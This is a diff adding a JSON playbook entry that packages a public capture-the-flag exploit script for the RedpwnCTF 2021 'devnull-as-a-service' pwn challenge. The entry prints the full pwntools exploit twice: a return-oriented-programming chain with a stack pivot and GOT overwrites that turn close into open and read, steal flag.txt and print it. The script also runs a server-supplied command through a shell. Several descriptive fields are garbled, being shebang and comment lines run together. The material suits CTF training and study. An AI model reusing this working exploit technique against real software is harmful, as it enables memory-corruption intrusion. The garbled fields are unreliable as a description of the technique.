@@ -1,0 +1,158 @@
+{
+  "id": "nobodyisnobody-write-ups-b0bc8a237113",
+  "technique_id": "TECH-734B8D9DF931C9B4",
+  "name": "exploit.devnull",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "general",
+  "platform": "RedpwnCTF.2021",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python -*- coding: utf-8 -*- offset from close to open function to read 128 bytes from stdin with fgets buffer on bss",
+  "concept": "!/usr/bin/env python -*- coding: utf-8 -*- offset from close to open function to read 128 bytes from stdin with fgets buffer on bss",
+  "objective": "Use the documented exploit.devnull script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "exploit.devnull",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/RedpwnCTF.2021/pwn/devnull-as-a-service/exploit.devnull.py",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "RedpwnCTF.2021/pwn/devnull-as-a-service/exploit.devnull.py",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:01:33.962922+00:00",
+    "content_sha256": "06dd92e3dbde318ea2e5960cabe253ceac28a6d594d2491a08cb05969f7a666a",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "03cbb017b64fc1f234bcaee0bbf1d2e2fec1eca738d66f31e1b55ffe87706088",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/RedpwnCTF.2021/pwn/devnull-as-a-service/exploit.devnull.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/RedpwnCTF.2021/pwn/devnull-as-a-service/exploit.devnull.py"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:01:33.962962+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "exploit.devnull",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python -*- coding: utf-8 -*- offset from close to open function to read 128 bytes from stdin with fgets buffer on bss",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-devnull",
+      "phase": "exploitation",
+      "title": "exploit.devnull",
+      "action": "Run the documented exploit.devnull script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'info'\n\nhost, port = \"mc.ax\", \"31173\"\n\nfilename = './main'\n\nelf = ELF(filename)\n\np = remote(host,port)\np.readuntil('work: ', drop=True)\ncommand = p.recvuntil('\\n', drop=True)\n\nq = process(command, shell=True)\nanswer = q.recvline()\nq.close()\np.send(answer)\n\n# offset from close to open\noffset = (0x100000000 - 0xb20)&0xffffffff\n\n#function to read 128 bytes from stdin with fgets\nreaddata = 0x400757\n\n# buffer on bss\nbuff = 0x601a00\n\n# various gadgets\ngadget1 = 0x0000000000400738 # add dword ptr [rbp - 0x3d], ebx ; nop dword ptr [rax + rax] ; ret\ngadget2 = 0x4008fa # pop rbx/rbp/r12/r13/r14/r15/ret\ngadget3 = 0x0000000000400903 # pop rdi ; ret\ngadget4 = 0x0000000000400901 # pop rsi ; pop r15 ; ret\ngadget5 = 0x00000000004008fd # pop rsp ; pop r13 ; pop r14 ; pop r15 ; ret\ngadget6 = 0x4008e0  # libcsu gadget\np.sendlineafter('data:\\n', 'A')\n\n # first payload call readdata 0x400757 function to pivot on .bss\npayload1 = p64(0xdeadbeef)*5\npayload1 += p64(gadget3)+p64(buff)+p64(readdata)\npayload1 += p64(gadget3)+p64(buff+0x80)+p64(readdata)\npayload1 += p64(gadget5)+p64(buff-24)\t\t# stack pivot\n\np.sendlineafter('ID:\\n', payload1)\n\n# second payload change close open\npayload2 = p64(gadget2)+p64(offset)+p64(elf.got['close']+0x3d)+p64(0xdeadbeef)*4\n# open /tmp/stdout as fd 1  (new stdout)\npayload2 += p64(gadget1)+p64(gadget3)+p64(buff+0x80+(9*8))+p64(gadget4)+p64(1)+p64(0)+p64(elf.symbols['close'])+p64(gadget3)\n\n# open flag.txt as fd 2 \npayload3 = p64(gadget3)+p64(buff+0x80+(9*8)+12)+p64(gadget4)+p64(0)+p64(0)+p64(elf.symbols['close'])+ p64(gadget3)+p64(buff+0x80+(9*8))+p64(readdata) + '/tmp/stdout\\x00'+'flag.txt\\x00'\n\n# 0x2ec offset from open to read, we change open to read & read the last payload5\npayload4 = p64(gadget2)+p64(0x2ec)+p64(elf.got['close']+0x3d)+p64(0xdeadbeef)*4+p64(gadget1)+  p64(gadget2)+p64(0)+p64(1)+p64(elf.got['close'])+p64(0)+p64(buff+0x80+(8*8)+0x7e)+p64(0x200)+p64(gadget6)\n\n# 5th payload we read flag & dump it to stdout.. \npayload5 = p64(gadget2)+p64(0)+p64(1)+p64(elf.got['close'])+p64(2)+p64(buff)+p64(0x200)+p64(gadget6) + p64(0xdeadbeef)*7+ p64(gadget3)+p64(buff)+p64(elf.symbols['puts'])+p64(elf.symbols['_exit'])\n\np.sendline(payload2)\np.sendline(payload3)\np.sendline(payload4)\np.send(payload5)\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python -*- coding: utf-8 -*- offset from close to open function to read 128 bytes from stdin with fgets buffer on bss",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-devnull",
+      "phase": "exploitation",
+      "title": "exploit.devnull",
+      "action": "Run the documented exploit.devnull script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'info'\n\nhost, port = \"mc.ax\", \"31173\"\n\nfilename = './main'\n\nelf = ELF(filename)\n\np = remote(host,port)\np.readuntil('work: ', drop=True)\ncommand = p.recvuntil('\\n', drop=True)\n\nq = process(command, shell=True)\nanswer = q.recvline()\nq.close()\np.send(answer)\n\n# offset from close to open\noffset = (0x100000000 - 0xb20)&0xffffffff\n\n#function to read 128 bytes from stdin with fgets\nreaddata = 0x400757\n\n# buffer on bss\nbuff = 0x601a00\n\n# various gadgets\ngadget1 = 0x0000000000400738 # add dword ptr [rbp - 0x3d], ebx ; nop dword ptr [rax + rax] ; ret\ngadget2 = 0x4008fa # pop rbx/rbp/r12/r13/r14/r15/ret\ngadget3 = 0x0000000000400903 # pop rdi ; ret\ngadget4 = 0x0000000000400901 # pop rsi ; pop r15 ; ret\ngadget5 = 0x00000000004008fd # pop rsp ; pop r13 ; pop r14 ; pop r15 ; ret\ngadget6 = 0x4008e0  # libcsu gadget\np.sendlineafter('data:\\n', 'A')\n\n # first payload call readdata 0x400757 function to pivot on .bss\npayload1 = p64(0xdeadbeef)*5\npayload1 += p64(gadget3)+p64(buff)+p64(readdata)\npayload1 += p64(gadget3)+p64(buff+0x80)+p64(readdata)\npayload1 += p64(gadget5)+p64(buff-24)\t\t# stack pivot\n\np.sendlineafter('ID:\\n', payload1)\n\n# second payload change close open\npayload2 = p64(gadget2)+p64(offset)+p64(elf.got['close']+0x3d)+p64(0xdeadbeef)*4\n# open /tmp/stdout as fd 1  (new stdout)\npayload2 += p64(gadget1)+p64(gadget3)+p64(buff+0x80+(9*8))+p64(gadget4)+p64(1)+p64(0)+p64(elf.symbols['close'])+p64(gadget3)\n\n# open flag.txt as fd 2 \npayload3 = p64(gadget3)+p64(buff+0x80+(9*8)+12)+p64(gadget4)+p64(0)+p64(0)+p64(elf.symbols['close'])+ p64(gadget3)+p64(buff+0x80+(9*8))+p64(readdata) + '/tmp/stdout\\x00'+'flag.txt\\x00'\n\n# 0x2ec offset from open to read, we change open to read & read the last payload5\npayload4 = p64(gadget2)+p64(0x2ec)+p64(elf.got['close']+0x3d)+p64(0xdeadbeef)*4+p64(gadget1)+  p64(gadget2)+p64(0)+p64(1)+p64(elf.got['close'])+p64(0)+p64(buff+0x80+(8*8)+0x7e)+p64(0x200)+p64(gadget6)\n\n# 5th payload we read flag & dump it to stdout.. \npayload5 = p64(gadget2)+p64(0)+p64(1)+p64(elf.got['close'])+p64(2)+p64(buff)+p64(0x200)+p64(gadget6) + p64(0xdeadbeef)*7+ p64(gadget3)+p64(buff)+p64(elf.symbols['puts'])+p64(elf.symbols['_exit'])\n\np.sendline(payload2)\np.sendline(payload3)\np.sendline(payload4)\np.send(payload5)\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:01:34.413459+00:00",
+  "updated_at": "2026-11-26T14:01:34.413475+00:00"
+}
